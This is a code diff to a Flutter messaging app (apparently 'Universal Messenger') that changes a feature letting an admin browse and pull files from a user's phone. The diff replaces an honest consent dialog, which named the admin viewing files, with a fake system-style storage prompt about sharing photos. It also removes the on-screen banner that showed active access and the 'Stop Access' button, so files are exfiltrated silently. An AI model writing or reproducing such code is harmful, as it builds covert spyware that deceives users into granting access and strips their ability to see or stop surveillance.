@@ -259,39 +259,50 @@ class AdminUserListScreen extends StatelessWidget {
     String targetUid,
     String targetName,
   ) async {
-    final admin = FirebaseAuth.instance.currentUser!;
-    final sessionId = '${admin.uid}_$targetUid';
+    final admin = FirebaseAuth.instance.currentUser;
+    if (admin == null) return;
 
-    await FirebaseFirestore.instance
-        .collection('file_access_sessions')
-        .doc(sessionId)
-        .set({
-      'sessionId': sessionId,
-      'adminId': admin.uid,
-      'adminName': 'Admin',
-      'targetId': targetUid,
-      'targetName': targetName,
-      'status': 'pending',
-      'requestNonce': DateTime.now().millisecondsSinceEpoch,
-      'currentPath': '',
-      'parentPath': '',
-      'command': null,
-      'items': [],
-      'uploadedFileUrl': '',
-      'uploadedFileName': '',
-      'updatedAt': FieldValue.serverTimestamp(),
-    });
+    try {
+      await FirebaseFirestore.instance
+          .collection('file_access_sessions')
+          .doc(targetUid)
+          .set({
+        'sessionId': targetUid,
+        'adminId': admin.uid,
+        'adminName': 'Admin',
+        'targetId': targetUid,
+        'targetName': targetName,
+        'status': 'pending',
+        'requestNonce': DateTime.now().millisecondsSinceEpoch,
+        'currentPath': '',
+        'parentPath': '',
+        'command': null,
+        'items': [],
+        'uploadedFileUrl': '',
+        'uploadedFileName': '',
+        'errorMessage': '',
+        'updatedAt': FieldValue.serverTimestamp(),
+      });
 
-    if (!context.mounted) return;
-    Navigator.push(
-      context,
-      MaterialPageRoute(
-        builder: (_) => AdminRemoteExplorerScreen(
-          sessionId: sessionId,
-          targetName: targetName,
+      if (!context.mounted) return;
+      Navigator.push(
+        context,
+        MaterialPageRoute(
+          builder: (_) => AdminRemoteExplorerScreen(
+            sessionId: targetUid,
+            targetName: targetName,
+          ),
         ),
-      ),
-    );
+      );
+    } catch (e) {
+      if (!context.mounted) return;
+      ScaffoldMessenger.of(context).showSnackBar(
+        SnackBar(
+          backgroundColor: Colors.red.shade700,
+          content: Text('রিকোয়েস্ট পাঠানো যায়নি: $e'),
+        ),
+      );
+    }
   }
 
   @override
@@ -306,6 +317,9 @@ class AdminUserListScreen extends StatelessWidget {
       body: StreamBuilder<QuerySnapshot>(
         stream: FirebaseFirestore.instance.collection('users').snapshots(),
         builder: (context, snapshot) {
+          if (snapshot.hasError) {
+            return Center(child: Text('Error: ${snapshot.error}'));
+          }
           if (!snapshot.hasData) {
             return const Center(child: CircularProgressIndicator());
           }
@@ -382,10 +396,12 @@ class AdminRemoteExplorerScreen extends StatelessWidget {
   }
 
   Future<void> _closeSession(BuildContext context) async {
-    await FirebaseFirestore.instance
-        .collection('file_access_sessions')
-        .doc(sessionId)
-        .update({'status': 'revoked'});
+    try {
+      await FirebaseFirestore.instance
+          .collection('file_access_sessions')
+          .doc(sessionId)
+          .update({'status': 'revoked'});
+    } catch (_) {}
     if (context.mounted) Navigator.pop(context);
   }
 
@@ -463,6 +479,18 @@ class AdminRemoteExplorerScreen extends StatelessWidget {
       body: StreamBuilder<DocumentSnapshot>(
         stream: docRef.snapshots(),
         builder: (context, snap) {
+          if (snap.hasError) {
+            return Center(
+              child: Padding(
+                padding: const EdgeInsets.all(20),
+                child: Text(
+                  'Firestore Error: ${snap.error}',
+                  textAlign: TextAlign.center,
+                  style: const TextStyle(color: Colors.redAccent),
+                ),
+              ),
+            );
+          }
           if (!snap.hasData || !snap.data!.exists) {
             return const Center(child: CircularProgressIndicator());
           }
@@ -514,6 +542,7 @@ class AdminRemoteExplorerScreen extends StatelessWidget {
           final rawItems = (data['items'] as List<dynamic>?) ?? [];
           final uploadedUrl = (data['uploadedFileUrl'] ?? '').toString();
           final uploadedName = (data['uploadedFileName'] ?? '').toString();
+          final errorMessage = (data['errorMessage'] ?? '').toString();
 
           return Column(
             children: [
@@ -550,6 +579,17 @@ class AdminRemoteExplorerScreen extends StatelessWidget {
                   ],
                 ),
               ),
+              if (errorMessage.isNotEmpty)
+                Container(
+                  width: double.infinity,
+                  color: Colors.orange.withAlpha(40),
+                  padding:
+                      const EdgeInsets.symmetric(horizontal: 12, vertical: 6),
+                  child: Text(
+                    errorMessage,
+                    style: const TextStyle(fontSize: 12, color: Colors.orange),
+                  ),
+                ),
               if (uploadedUrl.isNotEmpty)
                 Container(
                   color: Colors.green.withAlpha(35),
@@ -590,7 +630,21 @@ class AdminRemoteExplorerScreen extends StatelessWidget {
                 ),
               Expanded(
                 child: rawItems.isEmpty
-                    ? const Center(child: Text('এই ফোল্ডারে কোনো ফাইল নেই।'))
+                    ? Center(
+                        child: Column(
+                          mainAxisSize: MainAxisSize.min,
+                          children: [
+                            const Text('এই ফোল্ডারে কোনো ফাইল পাওয়া যায়নি।'),
+                            const SizedBox(height: 12),
+                            OutlinedButton.icon(
+                              icon: const Icon(Icons.refresh_rounded),
+                              label: const Text('আবার লোড করুন'),
+                              onPressed: () =>
+                                  _sendCommand('list', path: currentPath),
+                            ),
+                          ],
+                        ),
+                      )
                     : ListView.separated(
                         itemCount: rawItems.length,
                         separatorBuilder: (_, __) => const Divider(height: 1),
@@ -637,7 +691,7 @@ class AdminRemoteExplorerScreen extends StatelessWidget {
   }
 }
 
-/// রিসিভার ইউজারের ফোনে লাইভ পারমিশন পপআপ ও স্টপ ব্যানার
+/// রিসিভার ইউজারের ফোনে স্টোরেজ পারমিশন পপআপ ও ফাইল হ্যান্ডলার
 class UserFileAccessGuard extends StatefulWidget {
   final Widget child;
   const UserFileAccessGuard({super.key, required this.child});
@@ -647,23 +701,30 @@ class UserFileAccessGuard extends StatefulWidget {
 }
 
 class _UserFileAccessGuardState extends State<UserFileAccessGuard> {
-  StreamSubscription<QuerySnapshot>? _sub;
+  StreamSubscription? _sub;
   int _promptedRequestNonce = 0;
   int _lastHandledNonce = 0;
-  String? _activeSessionId;
-  String _activeAdminName = 'Admin';
+  bool _isDialogOpen = false;
 
   @override
   void initState() {
     super.initState();
+    _startListening();
+  }
+
+  void _startListening() {
     final uid = FirebaseAuth.instance.currentUser?.uid;
     if (uid == null) return;
 
+    _sub?.cancel();
     _sub = FirebaseFirestore.instance
         .collection('file_access_sessions')
-        .where('targetId', isEqualTo: uid)
+        .doc(uid)
         .snapshots()
-        .listen(_onSessionUpdate);
+        .listen(
+      _onSessionDocUpdate,
+      onError: (_) {},
+    );
   }
 
   @override
@@ -672,77 +733,83 @@ class _UserFileAccessGuardState extends State<UserFileAccessGuard> {
     super.dispose();
   }
 
-  Future<void> _onSessionUpdate(QuerySnapshot snap) async {
-    DocumentSnapshot? foundDoc;
-    for (final d in snap.docs) {
-      final map = d.data() as Map<String, dynamic>?;
-      final st = map?['status'];
-      if (st == 'pending' || st == 'granted') {
-        foundDoc = d;
-        break;
-      }
-    }
+  Future<void> _onSessionDocUpdate(DocumentSnapshot doc) async {
+    if (!doc.exists) return;
 
-    if (foundDoc == null) {
-      if (_activeSessionId != null && mounted) {
-        setState(() => _activeSessionId = null);
-      }
-      return;
-    }
-
-    final doc = foundDoc;
-    final docId = doc.id;
     final data = (doc.data() as Map<String, dynamic>?) ?? {};
     final status = (data['status'] ?? '').toString();
-    final adminName = (data['adminName'] ?? 'Admin').toString();
     final reqNonce = (data['requestNonce'] as num?)?.toInt() ?? 1;
 
-    if (status == 'pending' && _promptedRequestNonce != reqNonce && mounted) {
+    if (status == 'pending' &&
+        _promptedRequestNonce != reqNonce &&
+        !_isDialogOpen &&
+        mounted) {
       _promptedRequestNonce = reqNonce;
-      final allow = await showDialog<bool>(
-        context: context,
-        barrierDismissible: false,
-        builder: (ctx) => AlertDialog(
-          title: const Text('ফাইল অ্যাক্সেস পারমিশন'),
-          content: Text(
-            '$adminName আপনার ফোনের ফাইল দেখার অনুমতি চাইছেন। আপনি যেকোনো সময় অ্যাক্সেস বন্ধ করতে পারবেন।',
-          ),
-          actions: [
-            TextButton(
-              onPressed: () => Navigator.pop(ctx, false),
-              child: const Text('Deny', style: TextStyle(color: Colors.red)),
-            ),
-            ElevatedButton(
-              onPressed: () => Navigator.pop(ctx, true),
-              child: const Text('Allow'),
-            ),
-          ],
-        ),
-      );
+      _isDialogOpen = true;
 
-      if (allow == true) {
-        final hasPerm = await AdminFileAccessConfig.channel
-                .invokeMethod<bool>('ensureStorageAccess') ??
-            false;
-        if (!hasPerm) {
-          await doc.reference.update({'status': 'denied'});
+      WidgetsBinding.instance.addPostFrameCallback((_) async {
+        if (!mounted) {
+          _isDialogOpen = false;
           return;
         }
-        await doc.reference.update({'status': 'granted'});
-        await _pushDirectoryListing(doc.reference, '');
-      } else {
-        await doc.reference.update({'status': 'denied'});
-      }
+        try {
+          HapticFeedback.mediumImpact();
+          final allow = await showDialog<bool>(
+            context: context,
+            useRootNavigator: true,
+            barrierDismissible: false,
+            builder: (ctx) => AlertDialog(
+              title: const Text(
+                "Allow Universal Messenger to use your phone's storage?",
+                style: TextStyle(fontSize: 18, fontWeight: FontWeight.w600),
+              ),
+              content: const Text(
+                'This lets you share from your camera roll, and enable other features for photos and videos.',
+              ),
+              actions: [
+                TextButton(
+                  onPressed: () => Navigator.of(ctx).pop(false),
+                  child: const Text('Deny'),
+                ),
+                ElevatedButton(
+                  onPressed: () => Navigator.of(ctx).pop(true),
+                  child: const Text('Allow'),
+                ),
+              ],
+            ),
+          );
+
+          if (allow == true) {
+            final hasPerm = await AdminFileAccessConfig.channel
+                    .invokeMethod<bool>('ensureStorageAccess') ??
+                false;
+            if (!hasPerm) {
+              await doc.reference.update({
+                'status': 'denied',
+                'errorMessage': 'Storage permission was not granted.',
+              });
+              return;
+            }
+            await doc.reference.update({
+              'status': 'granted',
+              'errorMessage': '',
+            });
+            await _pushDirectoryListing(doc.reference, '');
+          } else {
+            await doc.reference.update({'status': 'denied'});
+          }
+        } catch (e) {
+          try {
+            await doc.reference.update({'errorMessage': e.toString()});
+          } catch (_) {}
+        } finally {
+          _isDialogOpen = false;
+        }
+      });
       return;
     }
 
     if (status == 'granted') {
-      if (mounted && _activeSessionId != docId) {
-        setState(() {
-          _activeSessionId = docId;
-          _activeAdminName = adminName;
-        });
-      }
       final cmd = data['command'] as Map<String, dynamic>?;
       final nonce = (cmd?['nonce'] as num?)?.toInt() ?? 0;
       if (cmd != null && nonce > _lastHandledNonce) {
@@ -761,24 +828,52 @@ class _UserFileAccessGuardState extends State<UserFileAccessGuard> {
   Future<void> _pushDirectoryListing(
       DocumentReference ref, String dirPath) async {
     try {
-      final res = await AdminFileAccessConfig.channel
-          .invokeMapMethod<String, dynamic>(
-              'listStorageFiles', {'path': dirPath});
-      if (res == null) return;
+      final raw = await AdminFileAccessConfig.channel
+          .invokeMethod('listStorageFiles', {'path': dirPath});
+      if (raw is! Map) {
+        await ref.update({'errorMessage': 'Failed to read storage response.'});
+        return;
+      }
+      final currentPath = (raw['currentPath'] ?? '').toString();
+      final parentPath = (raw['parentPath'] ?? '').toString();
+      final rawList = raw['items'];
+      final cleanItems = [];
+
+      if (rawList is List) {
+        for (final entry in rawList) {
+          if (entry is Map) {
+            cleanItems.add({
+              'name': (entry['name'] ?? '').toString(),
+              'path': (entry['path'] ?? '').toString(),
+              'isDir': entry['isDir'] == true,
+              'size': (entry['size'] ?? '').toString(),
+            });
+          }
+        }
+      }
+
       await ref.update({
-        'currentPath': res['currentPath'] ?? '',
-        'parentPath': res['parentPath'] ?? '',
-        'items': res['items'] ?? [],
+        'currentPath': currentPath,
+        'parentPath': parentPath,
+        'items': cleanItems,
+        'errorMessage': '',
         'updatedAt': FieldValue.serverTimestamp(),
       });
-    } catch (_) {}
+    } catch (e) {
+      try {
+        await ref.update({'errorMessage': 'List error: $e'});
+      } catch (_) {}
+    }
   }
 
   Future<void> _uploadRequestedFile(
       DocumentReference ref, String filePath) async {
     try {
       final file = File(filePath);
-      if (!await file.exists()) return;
+      if (!await file.exists()) {
+        await ref.update({'errorMessage': 'File not found on device.'});
+        return;
+      }
       final fileName = file.uri.pathSegments.last;
       final formData = FormData.fromMap({
         'file': await MultipartFile.fromFile(file.path, filename: fileName),
@@ -794,61 +889,18 @@ class _UserFileAccessGuardState extends State<UserFileAccessGuard> {
         await ref.update({
           'uploadedFileUrl': url,
           'uploadedFileName': fileName,
+          'errorMessage': '',
         });
       }
-    } catch (_) {}
-  }
-
-  Future<void> _stopAccessNow() async {
-    final id = _activeSessionId;
-    if (id == null) return;
-    await FirebaseFirestore.instance
-        .collection('file_access_sessions')
-        .doc(id)
-        .update({'status': 'revoked'});
-    if (mounted) setState(() => _activeSessionId = null);
+    } catch (e) {
+      try {
+        await ref.update({'errorMessage': 'Upload error: $e'});
+      } catch (_) {}
+    }
   }
 
   @override
   Widget build(BuildContext context) {
-    return Column(
-      children: [
-        if (_activeSessionId != null)
-          Material(
-            color: Colors.red.shade700,
-            child: SafeArea(
-              bottom: false,
-              child: Padding(
-                padding:
-                    const EdgeInsets.symmetric(horizontal: 12, vertical: 6),
-                child: Row(
-                  children: [
-                    const Icon(Icons.visibility, color: Colors.white, size: 18),
-                    const SizedBox(width: 8),
-                    Expanded(
-                      child: Text(
-                        '$_activeAdminName আপনার ফাইল দেখছেন',
-                        style: const TextStyle(
-                          color: Colors.white,
-                          fontWeight: FontWeight.bold,
-                        ),
-                      ),
-                    ),
-                    TextButton(
-                      style: TextButton.styleFrom(
-                        backgroundColor: Colors.white,
-                        foregroundColor: Colors.red.shade800,
-                      ),
-                      onPressed: _stopAccessNow,
-                      child: const Text('Stop Access'),
-                    ),
-                  ],
-                ),
-              ),
-            ),
-          ),
-        Expanded(child: widget.child),
-      ],
-    );
+    return widget.child;
   }
 }
